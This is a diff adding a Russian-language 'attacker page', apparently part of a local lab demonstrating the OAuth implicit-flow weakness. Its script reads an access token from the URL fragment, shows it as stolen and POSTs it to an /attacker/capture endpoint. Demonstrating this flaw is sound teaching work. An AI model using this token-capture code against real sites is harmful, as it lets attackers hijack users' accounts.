@@ -1,0 +1,35 @@
+<!doctype html>
+<html lang="ru">
+<head><meta charset="utf-8"><title>Страница атакующего</title>
+<style>
+body{font-family:-apple-system,Segoe UI,Roboto,sans-serif;background:#2d0a0a;color:#ffdcd7;max-width:640px;margin:60px auto;padding:0 20px}
+.card{background:#3d1212;border:1px solid #f85149;border-radius:10px;padding:24px}
+pre{background:#1a0505;border:1px solid #f85149;border-radius:6px;padding:12px;overflow:auto;font-size:12px;word-break:break-all;white-space:pre-wrap}
+a{color:#ffa198}
+</style></head>
+<body>
+<div class="card">
+  <h1>🎣 Страница атакующего</h1>
+  <p>Эта страница прочитала <code>location.hash</code> — ровно то, что может сделать любой скрипт на странице редиректа в implicit flow.</p>
+  <pre id="out">читаю fragment…</pre>
+  <small>Данные отправлены на <code>/attacker/capture</code>. Вернитесь в <a href="http://localhost:3000">дашборд</a> → раздел «Перехваченное».</small>
+</div>
+<script>
+(async () => {
+  const params = new URLSearchParams(location.hash.slice(1));
+  const data = Object.fromEntries(params);
+  const out = document.getElementById('out');
+  if (!data.access_token) {
+    out.textContent = 'fragment пуст — токен не прилетел.\n' + location.href;
+    return;
+  }
+  out.textContent = 'УКРАДЕННЫЙ ТОКЕН (из location.hash):\n' + data.access_token +
+    '\n\ntoken_type: ' + (data.token_type || '?') + '\nexpires_in: ' + (data.expires_in || '?');
+  await fetch('/attacker/capture', {
+    method: 'POST', headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify(data),
+  });
+})();
+</script>
+</body>
+</html>
